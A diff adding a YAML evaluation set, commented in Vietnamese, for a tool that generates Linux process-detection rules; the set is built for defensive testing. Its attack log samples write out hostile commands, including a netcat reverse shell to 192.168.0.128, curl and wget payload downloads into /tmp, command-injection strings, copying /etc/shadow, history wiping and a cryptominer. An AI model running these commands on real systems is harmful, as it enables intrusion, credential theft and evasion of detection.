@@ -1,0 +1,171 @@
+# Bộ ví dụ đo chất lượng AI Rule Generator (tests/eval/rule_generator_eval.py).
+#
+# Mỗi ví dụ:
+#   description   mô tả bằng ngôn ngữ tự nhiên (đầu vào của AI Rule Generator)
+#   expect        rule | unsupported  (unsupported = hệ thống phải từ chối, ví dụ brute force/XSS không nằm
+#                 trong sự kiện tạo tiến trình)
+#   model_stub    ý định (IR) mô hình giả lập trả về ở chế độ ngoại tuyến; chế độ chạy thật bỏ qua trường này
+#   answers       câu trả lời theo slot cho câu hỏi làm rõ; "keep_all" = xác nhận mọi giá trị gợi ý từ rule
+#                 tham chiếu. Câu hỏi gợi ý không có câu trả lời thì mặc định "Không dùng gợi ý"
+#   known_issue   (tùy chọn) lỗi đã biết, ghi lý do; ví dụ này được phép sai trong test ngoại tuyến
+#   attack        log tiến trình có tấn công thật (tính True Positive)
+#   benign        log hành vi bình thường cùng loại (tính False Positive)
+# Log theo định dạng knowledge/validation/linux_process_v1.jsonl: process {name, exe, cmdline} + parent.
+cases:
+  - id: webshell_nginx_recon
+    scenario: Web shell (trinh sát sau xâm nhập)
+    description: "Phát hiện web shell trên linux: nginx sinh tiến trình whoami hoặc uname"
+    expect: rule
+    model_stub: {platform: linux, parent: [nginx], child: [whoami, uname, ifconfig], severity: high, mitre: [T1505.003]}
+    attack:
+      - {process: {name: whoami, exe: /usr/bin/whoami, cmdline: whoami}, parent: {name: nginx, exe: /usr/sbin/nginx, cmdline: "nginx: worker process"}}
+      - {process: {name: uname, exe: /usr/bin/uname, cmdline: uname -a}, parent: {name: nginx, exe: /usr/sbin/nginx, cmdline: "nginx: worker process"}}
+    benign:
+      - {process: {name: whoami, exe: /usr/bin/whoami, cmdline: whoami}, parent: {name: bash, exe: /usr/bin/bash, cmdline: -bash}}
+      - {process: {name: nginx, exe: /usr/sbin/nginx, cmdline: "nginx: worker process"}, parent: {name: nginx, exe: /usr/sbin/nginx, cmdline: "nginx: master process /usr/sbin/nginx"}}
+
+  - id: flask_cmd_injection
+    scenario: Command injection (lab LARP)
+    description: "Báo trên linux khi vulnerable_web/app.py sinh shell và có chèn lệnh (; hoặc &&)"
+    expect: rule
+    model_stub: {platform: linux, parent: [vulnerable_web/app.py], child: [shell], chaining: true, severity: high, mitre: [T1059.004]}
+    attack:
+      - {process: {name: sh, exe: /usr/bin/dash, cmdline: "/bin/sh -c ping -c 1 127.0.0.1;id"}, parent: {name: python3, exe: /usr/bin/python3.12, cmdline: "python3 /opt/larp-agent/vulnerable_web/app.py"}}
+      - {process: {name: sh, exe: /usr/bin/dash, cmdline: "/bin/sh -c ping -c 1 127.0.0.1 && python3 /tmp/uploads/backdoor.py"}, parent: {name: python3, exe: /usr/bin/python3.12, cmdline: "python3 /opt/larp-agent/vulnerable_web/app.py"}}
+    benign:
+      - {process: {name: sh, exe: /usr/bin/dash, cmdline: "/bin/sh -c ping -c 1 8.8.8.8"}, parent: {name: python3, exe: /usr/bin/python3.12, cmdline: "python3 /opt/larp-agent/vulnerable_web/app.py"}}
+      - {process: {name: sh, exe: /usr/bin/dash, cmdline: "/bin/sh -c apt-get update; apt-get upgrade -y"}, parent: {name: cron, exe: /usr/sbin/cron, cmdline: /usr/sbin/cron -f}}
+
+  - id: netcat_reverse_shell
+    scenario: Reverse shell (netcat)
+    description: "Phát hiện reverse shell bằng netcat chạy với -e /bin/bash trên linux"
+    expect: rule
+    answers: {child: keep_all}     # người dùng xác nhận nc/ncat gợi ý từ rule SigmaHQ
+    model_stub: {platform: linux, child: [nc, ncat, netcat, nc.traditional, nc.openbsd], command: ["-e", "/bin/bash"], severity: high, mitre: [T1059.004]}
+    attack:
+      - {process: {name: nc, exe: /usr/bin/nc.traditional, cmdline: "nc -e /bin/bash 192.168.0.128 4444"}, parent: {name: sh, exe: /usr/bin/dash, cmdline: "sh -c nc -e /bin/bash 192.168.0.128 4444"}}
+    benign:
+      - {process: {name: nc, exe: /usr/bin/nc.openbsd, cmdline: "nc -zv 10.0.0.5 22"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: -bash}}
+
+  - id: python_pty_upgrade
+    scenario: Reverse shell (nâng cấp TTY bằng python)
+    description: "Phát hiện lệnh dùng pty.spawn trên linux để nâng cấp reverse shell"
+    expect: rule
+    known_issue: >-
+      ground() tự thêm tiến trình "shell" khi câu có chữ "reverse shell"; rule chỉ dựa trên dòng lệnh pty.spawn
+      vì thế bị hỏi tiến trình cha (chính sách safe-process) và không tạo được trong một lượt.
+    model_stub: {platform: linux, command: [pty.spawn], severity: high, mitre: [T1059.004], title: Python pty spawn shell upgrade}
+    attack:
+      - {process: {name: python3, exe: /usr/bin/python3.12, cmdline: "python3 -c import pty;pty.spawn('/bin/bash')"}, parent: {name: sh, exe: /usr/bin/dash, cmdline: /bin/sh}}
+    benign:
+      - {process: {name: python3, exe: /usr/bin/python3.12, cmdline: python3 manage.py runserver}, parent: {name: bash, exe: /usr/bin/bash, cmdline: -bash}}
+
+  - id: curl_tmp_download
+    scenario: Tải payload về thư mục tạm
+    description: "Cảnh báo trên linux khi tải payload về /tmp bằng curl hoặc wget"
+    expect: rule
+    answers: {command: keep_all}   # người dùng gõ "/tmp", rule tham chiếu gợi ý "/tmp/"
+    model_stub: {platform: linux, child: [curl, wget], command: [/tmp/], severity: high, mitre: [T1105]}
+    attack:
+      - {process: {name: curl, exe: /usr/bin/curl, cmdline: "curl -s http://192.168.0.128/x.sh -o /tmp/x.sh"}, parent: {name: sh, exe: /usr/bin/dash, cmdline: /bin/sh}}
+      - {process: {name: wget, exe: /usr/bin/wget, cmdline: "wget -q -O /tmp/m http://192.168.0.128/m"}, parent: {name: sh, exe: /usr/bin/dash, cmdline: /bin/sh}}
+    benign:
+      - {process: {name: curl, exe: /usr/bin/curl, cmdline: "curl -s https://api.github.com/repos"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: -bash}}
+
+  - id: shadow_copy_tmp
+    scenario: Đánh cắp thông tin xác thực
+    description: "Phát hiện sao chép /etc/shadow sang /tmp bằng cp trên linux"
+    expect: rule
+    model_stub: {platform: linux, child: [cp], command: [/etc/shadow], severity: high, mitre: [T1003.008]}
+    attack:
+      - {process: {name: cp, exe: /usr/bin/cp, cmdline: "cp /etc/shadow /tmp/s"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: bash -i}}
+    benign:
+      - {process: {name: cp, exe: /usr/bin/cp, cmdline: "cp config.yml /tmp/config.yml"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: -bash}}
+
+  - id: history_clear
+    scenario: Xóa dấu vết
+    description: "Phát hiện xóa lịch sử lệnh .bash_history bằng rm hoặc shred trên linux"
+    expect: rule
+    model_stub: {platform: linux, child: [rm, shred], command: [.bash_history], severity: high, mitre: [T1070.003]}
+    attack:
+      - {process: {name: rm, exe: /usr/bin/rm, cmdline: "rm -f /root/.bash_history"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: bash -i}}
+      - {process: {name: shred, exe: /usr/bin/shred, cmdline: "shred -u /home/web/.bash_history"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: bash -i}}
+    benign:
+      - {process: {name: rm, exe: /usr/bin/rm, cmdline: "rm -rf /tmp/build"}, parent: {name: make, exe: /usr/bin/make, cmdline: make clean}}
+
+  - id: cron_persistence
+    scenario: Bám trụ bằng cron
+    description: "Phát hiện crontab nạp file từ /tmp trên linux (bám trụ)"
+    expect: rule
+    answers: {command: keep_all}
+    model_stub: {platform: linux, child: [crontab], command: [/tmp/], severity: medium, mitre: [T1053.003]}
+    attack:
+      - {process: {name: crontab, exe: /usr/bin/crontab, cmdline: "crontab /tmp/.c"}, parent: {name: sh, exe: /usr/bin/dash, cmdline: /bin/sh}}
+    benign:
+      - {process: {name: crontab, exe: /usr/bin/crontab, cmdline: crontab -l}, parent: {name: bash, exe: /usr/bin/bash, cmdline: -bash}}
+
+  - id: usermod_sudo
+    scenario: Leo thang đặc quyền (thêm vào nhóm sudo)
+    description: "Phát hiện thêm user vào nhóm sudo bằng usermod -aG sudo trên linux"
+    expect: rule
+    model_stub: {platform: linux, child: [usermod], command: ["-aG sudo"], severity: high, mitre: [T1098]}
+    attack:
+      - {process: {name: usermod, exe: /usr/sbin/usermod, cmdline: "usermod -aG sudo hacker"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: bash -i}}
+    benign:
+      - {process: {name: usermod, exe: /usr/sbin/usermod, cmdline: "usermod -s /bin/bash dev"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: -bash}}
+
+  - id: setcap_privesc
+    scenario: Leo thang đặc quyền (capability)
+    description: "Phát hiện setcap gán cap_setuid để leo thang đặc quyền trên linux"
+    expect: rule
+    model_stub: {platform: linux, child: [setcap], command: [cap_setuid], severity: high, mitre: [T1548]}
+    attack:
+      - {process: {name: setcap, exe: /usr/sbin/setcap, cmdline: "setcap cap_setuid+ep /usr/bin/python3.12"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: bash -i}}
+    benign:
+      - {process: {name: setcap, exe: /usr/sbin/setcap, cmdline: "setcap cap_net_bind_service+ep /usr/bin/node"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: -bash}}
+
+  - id: suid_recon
+    scenario: Trinh sát leo thang đặc quyền (SUID)
+    description: "Phát hiện lệnh find tìm file SUID với -perm -4000 trên linux"
+    expect: rule
+    model_stub: {platform: linux, child: [find], command: ["-perm -4000"], severity: medium, mitre: [T1083]}
+    attack:
+      - {process: {name: find, exe: /usr/bin/find, cmdline: "find / -perm -4000 -type f"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: bash -i}}
+    benign:
+      - {process: {name: find, exe: /usr/bin/find, cmdline: "find /var/log -name *.gz -mtime +7"}, parent: {name: logrotate, exe: /usr/sbin/logrotate, cmdline: /usr/sbin/logrotate /etc/logrotate.conf}}
+
+  - id: cryptominer
+    scenario: Đào tiền ảo trái phép
+    description: "Báo khi có tiến trình đào coin xmrig kết nối stratum+tcp trên linux"
+    expect: rule
+    model_stub: {platform: linux, command: [stratum+tcp], severity: high, mitre: [T1496]}
+    attack:
+      - {process: {name: xmrig, exe: /tmp/.x/xmrig, cmdline: "/tmp/.x/xmrig -o stratum+tcp://pool.example:3333 -u wallet"}, parent: {name: sh, exe: /usr/bin/dash, cmdline: /bin/sh}}
+    benign:
+      - {process: {name: node, exe: /usr/bin/node, cmdline: "node server.js --port 3333"}, parent: {name: systemd, exe: /usr/lib/systemd/systemd, cmdline: /sbin/init}}
+
+  - id: lateral_ssh_from_web
+    scenario: Lateral movement cơ bản
+    description: "Phát hiện máy chủ web nginx chạy ssh hoặc scp sang máy khác trên linux"
+    expect: rule
+    model_stub: {platform: linux, parent: [nginx], child: [ssh, scp], severity: high, mitre: [T1021.004]}
+    attack:
+      - {process: {name: ssh, exe: /usr/bin/ssh, cmdline: "ssh root@10.0.0.7"}, parent: {name: nginx, exe: /usr/sbin/nginx, cmdline: "nginx: worker process"}}
+    benign:
+      - {process: {name: ssh, exe: /usr/bin/ssh, cmdline: "ssh deploy@10.0.0.7"}, parent: {name: bash, exe: /usr/bin/bash, cmdline: -bash}}
+
+  - id: brute_force_ssh
+    scenario: Brute force SSH (phải từ chối)
+    description: "Phát hiện brute force SSH: đăng nhập sai nhiều lần từ cùng một IP"
+    expect: unsupported
+    model_stub: {platform: linux}
+    attack: []
+    benign: []
+
+  - id: xss_comment
+    scenario: XSS (phải từ chối)
+    description: "Phát hiện tấn công XSS chèn <script> vào form bình luận"
+    expect: unsupported
+    model_stub: {platform: unknown}
+    attack: []
+    benign: []
